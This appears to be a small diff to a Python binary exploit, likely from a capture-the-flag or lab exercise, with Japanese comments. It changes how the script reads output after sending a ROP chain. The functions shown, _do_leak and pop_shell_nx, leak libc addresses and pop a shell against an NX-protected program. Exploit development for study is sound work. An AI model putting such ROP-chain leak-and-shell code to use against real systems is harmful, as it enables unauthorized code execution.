@@ -95,7 +95,7 @@ def _do_leak(mfd, elf, libc):
     os.write(mfd, chain + b"\n")
     time.sleep(0.2)
     os.write(mfd, b"\x04")        # EOF → ループ脱出 → チェーン発火
-    data = read_for(mfd, want_lines=2)
+    data = read_for(mfd, 0.6)
     idx = data.find(b"\n")        # エコー行の終端。直後 6 バイトがリーク
     if idx < 0 or len(data) < idx + 7:
         return None
@@ -161,7 +161,7 @@ def pop_shell_nx(retries=12):
         os.write(mfd, stage1 + b"\n")
         time.sleep(0.15)
         os.write(mfd, b"\x04")                       # EOF → 1 段目発火(leak + read 待ち)
-        data = read_for(mfd, want_lines=2)
+        data = read_for(mfd, 0.6)
         idx = data.find(b"\n")
         if idx < 0 or len(data) < idx + 7:
             p.kill(); os.close(mfd); os.close(sfd); continue
